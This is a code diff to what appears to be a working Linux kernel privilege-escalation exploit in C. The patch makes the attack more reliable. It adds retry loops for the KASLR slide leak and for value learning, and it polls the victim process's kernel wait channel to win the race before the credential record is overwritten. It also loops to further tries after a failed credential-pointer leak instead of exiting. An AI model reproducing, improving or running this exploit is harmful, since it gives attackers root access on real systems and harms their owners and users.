@@ -452,6 +452,10 @@ static unsigned long long leak_slide(int *ok)
     ft = uhid_open();
     fp = uhid_open();
     if (ft < 0 || fp < 0) {
+        if (ft >= 0)
+            close(ft);
+        if (fp >= 0)
+            close(fp);
         free(raw);
         return 0;
     }
@@ -1009,7 +1013,7 @@ static int exploit_main(int argc, char **argv)
     unsigned char *buf;
     unsigned char rep[2] = { 0x02, 0x02 };
     int slide_ok = 0;
-    unsigned long long slide, ctl, cred = 0;
+    unsigned long long slide = 0, ctl, cred = 0;
     int ft = -1, fp = -1, ft1 = -1, fp1 = -1, ft2 = -1, fp2 = -1, value = -1;
     pid_t victim = -1;
     int gp[2] = { -1, -1 }, rp[2] = { -1, -1 };
@@ -1039,7 +1043,11 @@ static int exploit_main(int argc, char **argv)
     if (!buf)
         return 1;
 
-    slide = leak_slide(&slide_ok);
+    for (int attempt = 0; attempt < 4 && !slide_ok; attempt++) {
+        if (attempt)
+            printf("[ch] slide leak retry %d\n", attempt);
+        slide = leak_slide(&slide_ok);
+    }
     if (!slide_ok) {
         puts("[ch] slide leak failed");
         return 1;
@@ -1111,6 +1119,13 @@ static int exploit_main(int argc, char **argv)
     puts("");
     printf("[ch] switch value=%d", value);
     puts("");
+    for (int attempt = 1; attempt < 4 && value < 0; attempt++) {
+        printf("[ch] learn retry %d\n", attempt);
+        usleep(20000);
+        value = learn_value(ft, fp, "p1/touch", rep, sizeof(rep));
+        printf("[ch] switch value=%d", value);
+        puts("");
+    }
     if (value < 0) {
         puts("[ch] learn failed");
         return 1;
@@ -1323,26 +1338,35 @@ static int exploit_main(int argc, char **argv)
         trace_clear();
         wr(TR "/tracing_on", "1");
         (void)!write(gp[1], "G", 1);
-        usleep(180000);
         {
             char vw[96] = "?";
-            int vst = proc_state(victim);
-            int vblocked;
+            int vst = '?';
+            int vblocked = 0;
+            long deadline = now_ms() + 180;
 
-            proc_wchan_copy(victim, vw, sizeof(vw));
-            vblocked = vst == 'D' &&
-                (proc_wchan_has(victim, "exec_mmap") ||
-                 proc_wchan_has(victim, "exec_mm_release") ||
-                 proc_wchan_has(victim, "begin_new_exec") ||
-                 proc_wchan_has(victim, "rwsem") ||
-                 proc_wchan_has(victim, "down_write") ||
-                 proc_wchan_has(victim, "down_read") ||
-                 proc_wchan_has(victim, "mmap") ||
-                 proc_wchan_has(victim, "execve"));
+            /* prepare_creds has already run once this wchan sticks. Stop
+             * the ring then: the old blind 180 ms kept every kmalloc and
+             * the credential record was the one that got overwritten. */
+            while (now_ms() < deadline) {
+                vst = proc_state(victim);
+                proc_wchan_copy(victim, vw, sizeof(vw));
+                vblocked = vst == 'D' &&
+                    (proc_wchan_has(victim, "exec_mmap") ||
+                     proc_wchan_has(victim, "exec_mm_release") ||
+                     proc_wchan_has(victim, "begin_new_exec") ||
+                     proc_wchan_has(victim, "rwsem") ||
+                     proc_wchan_has(victim, "down_write") ||
+                     proc_wchan_has(victim, "down_read") ||
+                     proc_wchan_has(victim, "mmap") ||
+                     proc_wchan_has(victim, "execve"));
+                if (vblocked)
+                    break;
+                usleep(1000);
+            }
+            wr(TR "/tracing_on", "0");
             if (!vblocked) {
                 printf("[ch] try %d: order wrong (state=%c wchan=%s)\n", t,
                        vst, vw);
-                wr(TR "/tracing_on", "0");
                 hold_release();
                 kill(victim, SIGKILL);
                 waitpid(victim, NULL, WNOHANG);
@@ -1691,16 +1715,19 @@ static int exploit_main(int argc, char **argv)
 
             printf("[rw] caponly=%d rootw=%d\n", caponly, getenv("ROOTW") ? 1 : 0);
             /* The upstream ROOTW path returned before its later !cred guard.
-             * Never turn a failed credential leak into writes near address 0. */
+             * Never turn a failed credential leak into writes near address 0.
+             * The window itself was not written, so take another of the
+             * twelve tries instead of ending the boot. */
             if (!cred || (cred >> 48) != 0xffffULL) {
                 printf("[-] refusing invalid credential pointer: %#llx\n", cred);
                 wr(TR "/tracing_on", "0");
                 hold_release();
+                kill(victim, SIGKILL);
+                waitpid(victim, NULL, WNOHANG);
                 hold_kill_parker();
                 close(gp[1]);
                 close(rp[0]);
-                waitpid(victim, NULL, WNOHANG);
-                return 1;
+                continue;
             }
             if (getenv("SELINUX")) {
                 spray_drain();
